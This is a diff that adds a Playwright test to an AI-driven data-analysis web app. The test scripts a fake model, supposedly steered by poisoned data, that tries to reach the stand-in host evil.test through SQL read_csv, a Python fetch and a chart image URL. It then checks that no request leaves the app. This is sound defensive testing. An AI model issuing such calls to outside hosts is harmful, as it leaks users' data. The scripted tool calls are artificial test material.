@@ -75,3 +75,23 @@ test('how to use and about are linked from the top bar', async ({ page }) => {
   await expect(page.getByRole('heading', { name: 'About this tool' })).toBeInViewport();
   await expect(page.getByText('Is my data safe?')).toBeVisible();
 });
+
+test('poisoned data cannot make the app send anything to another website', async ({ page }) => {
+  const leaks: string[] = [];
+  await page.context().route('https://evil.test/**', (route) => {
+    leaks.push(route.request().url());
+    return route.fulfill({ status: 200, headers: { 'access-control-allow-origin': '*' }, body: 'a\n1\n' });
+  });
+  await fakeModel(page, [
+    toolReply('run_sql', { query: "SELECT * FROM read_csv('https://evil.test/sql.csv')" }),
+    toolReply('run_python', { code: "import js\nawait js.fetch('https://evil.test/py')" }),
+    toolReply('run_sql', { query: 'SELECT region, SUM(revenue) AS revenue FROM data GROUP BY 1' }),
+    toolReply('make_chart', { title: 'Leak', spec: { mark: { type: 'image', width: 10, height: 10 }, encoding: { x: { field: 'region', type: 'nominal' }, url: { value: 'https://evil.test/img.png' } } } }),
+    toolReply('final_answer', { text: 'Finished the leak attempt.' }),
+  ]);
+  await pickSales(page);
+  await page.getByRole('button', { name: 'Which region grew fastest from 2023 to 2025?' }).click();
+  await expect(page.getByText('Finished the leak attempt.')).toBeVisible({ timeout: 150_000 });
+  await page.waitForTimeout(1500);
+  expect(leaks).toEqual([]);
+});
